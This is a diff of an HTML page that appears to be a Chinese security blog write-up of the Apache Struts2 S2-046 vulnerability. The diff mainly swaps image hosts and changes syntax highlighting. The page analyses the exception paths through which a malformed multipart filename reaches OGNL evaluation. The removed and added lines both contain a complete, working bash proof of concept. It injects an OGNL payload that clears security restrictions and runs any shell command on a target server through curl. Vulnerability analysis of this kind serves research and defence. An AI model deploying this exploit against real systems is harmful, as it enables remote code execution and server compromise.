@@ -120,40 +120,40 @@
 <ul>
 <li>本地搭建漏洞测试环境</li>
 </ul>
-<div align="center"><img class="img-responsive" src="http://jenisec.nos-eastchina1.126.net/struts2/s2-046-1.png" alt="s2-046-1" /></div>
+<div align="center"><img class="img-responsive" src="https://img.jenisec.org/struts2/s2-046-1.png" alt="s2-046-1" /></div>
 
 <ul>
 <li>漏洞验证成功</li>
 </ul>
-<div align="center"><img class="img-responsive" src="http://jenisec.nos-eastchina1.126.net/struts2/s2-046-2.png" alt="s2-046-2" /></div>
+<div align="center"><img class="img-responsive" src="https://img.jenisec.org/struts2/s2-046-2.png" alt="s2-046-2" /></div>
 
 <p><strong><em>漏洞分析</em></strong></p>
 <p>S2-046存在两个触发点: Content-Length 的长度值超长和 Content-Disposition 的 filename 存在空字节。</p>
 <p>第一个触发点在 JakartaStreamMultiPartRequest 类中，超长的 content-length 引发异常，异常交由 processUpload 函数处理，导致漏洞触发。</p>
-<div align="center"><img class="img-responsive" src="http://jenisec.nos-eastchina1.126.net/struts2/s2-046-3.png" alt="s2-046-3" /></div>
+<div align="center"><img class="img-responsive" src="https://img.jenisec.org/struts2/s2-046-3.png" alt="s2-046-3" /></div>
 
 <p>其中问题存在于 LOG.warn("Skipped stream '#0', request maximum size (#1) exceeded.", itemStream.getName(), maxSize) 语句中，Content-Disposition 的 filename 存在空字节，引发的异常信息被传入 addFileSkippedError 函数，之后 fileName 内容被 buildErrorMessage 处理。</p>
-<div align="center"><img class="img-responsive" src="http://jenisec.nos-eastchina1.126.net/struts2/s2-046-4.png" alt="s2-046-4" /></div>
+<div align="center"><img class="img-responsive" src="https://img.jenisec.org/struts2/s2-046-4.png" alt="s2-046-4" /></div>
 
 <p>之后和 s2-045 相同，异常信息传递到 LocalizedTextUtil.findText 函数，根据官方对该函数的介绍，异常消息被传入 TextParseUtil.ParsedValueEvaluator 对象的 evaluate 方法中，从而导致代码执行。</p>
 <p>第二个触发点在 streams.class 中，在对 filename 进行检查时，如果 filename 存在问题，也会引发异常。</p>
-<div align="center"><img class="img-responsive" src="http://jenisec.nos-eastchina1.126.net/struts2/s2-046-5.png" alt="s2-046-5" /></div>
+<div align="center"><img class="img-responsive" src="https://img.jenisec.org/struts2/s2-046-5.png" alt="s2-046-5" /></div>
 
 <p>异常信息最终进入 JakartaStreamMultiPartRequest 类，之后依旧交由 buildErrorMessage 处理，从而触发漏洞。</p>
-<div align="center"><img class="img-responsive" src="http://jenisec.nos-eastchina1.126.net/struts2/s2-046-6.png" alt="s2-046-6" /></div>
+<div align="center"><img class="img-responsive" src="https://img.jenisec.org/struts2/s2-046-6.png" alt="s2-046-6" /></div>
 
 <p><strong><em>漏洞POC(bash版)</em></strong></p>
-<div class="highlight"><pre><span></span><span class="nt">url</span><span class="o">=$</span><span class="nt">1</span>
-<span class="nt">cmd</span><span class="o">=$</span><span class="nt">2</span>
-<span class="nt">shift</span>
-<span class="nt">shift</span>
+<div class="highlight"><pre><span></span><code><span class="n">url</span><span class="o">=$</span><span class="mi">1</span>
+<span class="n">cmd</span><span class="o">=$</span><span class="mi">2</span>
+<span class="n">shift</span>
+<span class="n">shift</span>
 
-<span class="nt">boundary</span><span class="o">=</span><span class="s2">&quot;---------------------------735323031399963166993862150&quot;</span>
-<span class="nt">content_type</span><span class="o">=</span><span class="s2">&quot;multipart/form-data; boundary=$boundary&quot;</span>
-<span class="nt">payload</span><span class="o">=$(</span><span class="nt">echo</span> <span class="s2">&quot;%{(#nike=&#39;multipart/form-data&#39;).(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context</span><span class="cp">[</span><span class="s1">&#39;com.opensymphony.xwork2.ActionContext.container&#39;</span><span class="cp">]</span><span class="s2">).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd=&#39;&quot;</span><span class="o">$</span><span class="nt">cmd</span><span class="s2">&quot;&#39;).(#iswin=(@java.lang.System@getProperty(&#39;os.name&#39;).toLowerCase().contains(&#39;win&#39;))).(#cmds=(#iswin?{&#39;cmd.exe&#39;,&#39;/c&#39;,#cmd}:{&#39;/bin/bash&#39;,&#39;-c&#39;,#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}&quot;</span><span class="o">)</span>
+<span class="n">boundary</span><span class="o">=</span><span class="s2">&quot;---------------------------735323031399963166993862150&quot;</span>
+<span class="n">content_type</span><span class="o">=</span><span class="s2">&quot;multipart/form-data; boundary=$boundary&quot;</span>
+<span class="n">payload</span><span class="o">=$</span><span class="p">(</span><span class="n">echo</span><span class="w"> </span><span class="s2">&quot;%{(#nike=&#39;multipart/form-data&#39;).(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context[&#39;com.opensymphony.xwork2.ActionContext.container&#39;]).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd=&#39;&quot;</span><span class="o">$</span><span class="n">cmd</span><span class="s2">&quot;&#39;).(#iswin=(@java.lang.System@getProperty(&#39;os.name&#39;).toLowerCase().contains(&#39;win&#39;))).(#cmds=(#iswin?{&#39;cmd.exe&#39;,&#39;/c&#39;,#cmd}:{&#39;/bin/bash&#39;,&#39;-c&#39;,#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}&quot;</span><span class="p">)</span>
 
-<span class="nt">printf</span> <span class="nt">--</span> <span class="s2">&quot;--$boundary\r\nContent-Disposition: form-data; name=\&quot;foo\&quot;; filename=\&quot;%s\0b\&quot;\r\nContent-Type: text/plain\r\n\r\nx\r\n--$boundary--\r\n\r\n&quot;</span> <span class="s2">&quot;$payload&quot;</span> <span class="o">|</span> <span class="nt">curl</span> <span class="s2">&quot;$url&quot;</span> <span class="nt">-H</span> <span class="s2">&quot;Content-Type: $content_type&quot;</span> <span class="nt">-H</span> <span class="s2">&quot;Expect: &quot;</span> <span class="nt">-H</span> <span class="s2">&quot;Connection: close&quot;</span> <span class="nt">--connect-time</span> <span class="nt">20</span> <span class="nt">--data-binary</span> <span class="p">@</span><span class="k">-</span> <span class="o">$@</span>
-</pre></div>
+<span class="n">printf</span><span class="w"> </span><span class="o">--</span><span class="w"> </span><span class="s2">&quot;--$boundary</span><span class="se">\r\n</span><span class="s2">Content-Disposition: form-data; name=</span><span class="se">\&quot;</span><span class="s2">foo</span><span class="se">\&quot;</span><span class="s2">; filename=</span><span class="se">\&quot;</span><span class="si">%s</span><span class="se">\0</span><span class="s2">b</span><span class="se">\&quot;\r\n</span><span class="s2">Content-Type: text/plain</span><span class="se">\r\n\r\n</span><span class="s2">x</span><span class="se">\r\n</span><span class="s2">--$boundary--</span><span class="se">\r\n\r\n</span><span class="s2">&quot;</span><span class="w"> </span><span class="s2">&quot;$payload&quot;</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">curl</span><span class="w"> </span><span class="s2">&quot;$url&quot;</span><span class="w"> </span><span class="o">-</span><span class="n">H</span><span class="w"> </span><span class="s2">&quot;Content-Type: $content_type&quot;</span><span class="w"> </span><span class="o">-</span><span class="n">H</span><span class="w"> </span><span class="s2">&quot;Expect: &quot;</span><span class="w"> </span><span class="o">-</span><span class="n">H</span><span class="w"> </span><span class="s2">&quot;Connection: close&quot;</span><span class="w"> </span><span class="o">--</span><span class="n">connect</span><span class="o">-</span><span class="n">time</span><span class="w"> </span><span class="mi">20</span><span class="w"> </span><span class="o">--</span><span class="n">data</span><span class="o">-</span><span class="n">binary</span><span class="w"> </span><span class="err">@</span><span class="o">-</span><span class="w"> </span><span class="o">$</span><span class="err">@</span>
+</code></pre></div>
         <hr />
         <p>作者:&#160; &#160;JenI&#160; &#160;转载请注明出处，谢谢</p>
     </article>
